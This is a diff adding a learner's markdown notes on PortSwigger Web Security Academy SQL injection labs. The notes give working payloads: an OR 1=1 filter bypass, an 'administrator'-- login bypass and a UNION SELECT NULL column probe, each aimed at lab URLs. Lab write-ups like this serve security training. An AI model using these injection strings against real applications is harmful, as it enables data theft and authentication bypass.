@@ -1,0 +1,28 @@
+# SQL injection with PortSwigger
+
+## Task 1: Lab: SQL injection vulnerability in WHERE clause allowing retrieval of hidden data
+
+'''
+This the main url:
+https://0af3008d0354b9cd807f7b3b000200a7.web-security-academy.net/
+
+And when you select 'Corporate gifts', you get this: https://0af3008d0354b9cd807f7b3b000200a7.web-security-academy.net/filter?category=Corporate+gifts
+
+
+Answer (+OR+1=1--)
+https://0af3008d0354b9cd807f7b3b000200a7.web-security-academy.net/filter?category=Corporate+gifts'+OR+1=1--
+'''
+
+## Task2: Lab: SQL injection vulnerability allowing login bypass
+'''
+set username to 'administrator'--'
+and password to anything
+'''
+
+## Task3: SQL injection UNION attack, determining the number of columns returned by the query
+'''
+setting category to +UNION+SELECT+NULL,NULL--
+'''
+
+## Other injections
+- wr4hji4br45rmnpuiw5z	-	SQL injection UNION attack, retrieving data from other tables
